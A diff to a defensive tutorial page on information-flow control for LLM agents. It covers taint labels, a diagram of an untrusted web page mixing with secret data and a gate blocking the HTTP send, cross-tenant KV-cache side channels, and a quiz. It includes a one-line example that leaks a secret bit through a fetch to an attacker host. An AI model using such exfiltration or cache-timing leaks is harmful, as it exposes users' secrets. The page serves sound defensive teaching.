@@ -20,7 +20,7 @@ flowchart LR
     classDef untrusted fill:#ffebe9,stroke:#cf222e,color:#82071e
     classDef control fill:#fff8c5,stroke:#9a6700,color:#4d2d00
 
-    Priv["🟪 Private File<br/>C=SECRET · I=TRUSTED"]:::secret --> Mix["🧠 LLM Context / Output<br/>Join label: C=SECRET · I=UNTRUSTED"]:::untrusted
+    Priv["🟪 Private File<br/>C=SECRET · I=VERIFIED"]:::secret --> Mix["🧠 LLM Context / Output<br/>Join label: C=SECRET · I=UNTRUSTED"]:::untrusted
     Web["🟥 Web Page<br/>C=PUBLIC · I=UNTRUSTED"]:::untrusted --> Mix
     Mix -->|"attempts HTTP send"| Gate{"🟨 Deterministic IFC Gate<br/>Allow write-down or<br/>tainted tool call?"}:::control
     Gate -->|"Denied unless explicit<br/>trusted endorsement"| Drop["🛡️ Blocked before sink"]:::trusted
@@ -47,7 +47,7 @@ When an agent runtime uses **taint tracking**, touching an untrusted page stains
 label(A + B) = ( max_confidentiality(A, B),  min_integrity(A, B) )
 ```
 
-**Important subtlety:** Data can also leak via **control flow** (`if secret_bit == 1: fetch("attacker.invalid/1")`) or **microarchitectural/cache side channels** — notably **cross-tenant LLM KV-cache / prefix-cache sharing**, where timing differences leak another tenant's secret system prompt or RAG prefix (`never share KV/prefix-cache blocks across tenants or ACL tiers`, `D15`, `M04`). In `CaMeL` (§6.4 & §7, `arXiv:2503.18813`), standard data tracking alone misses conditional leaks; **STRICT mode** propagates dependencies from conditionals too, though timing channels require physical isolation.
+**Important subtlety:** Data can also leak via **control flow** (`if secret_bit == 1: fetch("attacker.invalid/1")`) or **microarchitectural/cache side channels** — notably **cross-tenant LLM KV-cache / prefix-cache sharing** (`vLLM APC`, `SGLang RadixAttention`), where timing or eviction differences leak another tenant's secret system prompt or RAG prefix (`enforce per-tenant cache_salt or dedicated ACL prefill pools, or disable shared APC`, `D15`, `M04`). In `CaMeL` (§6.4 & §7, `arXiv:2503.18813`), standard data tracking alone misses conditional leaks; **STRICT mode** propagates dependencies from conditionals too, though timing channels require physical isolation.
 
 ### 3 · Declassification & endorsement (how real apps still stay useful)
 
@@ -68,7 +68,7 @@ A system that never lets high-C data out or low-I data in cannot send emails or 
 
 ## ✅ Check yourself
 
-<details><summary>Question 1: If a prompt combines `C=PUBLIC, I=UNTRUSTED` web text with `C=SECRET, I=TRUSTED` customer PII, what is the join label?</summary>
+<details><summary>Question 1: If a prompt combines `C=PUBLIC, I=UNTRUSTED` web text with `C=SECRET, I=VERIFIED` customer PII, what is the join label?</summary>
 
 `C = SECRET` (higher secrecy) and `I = UNTRUSTED` (lower trustworthiness) — meaning the output must neither leave to external sinks nor trigger privileged state changes.
 
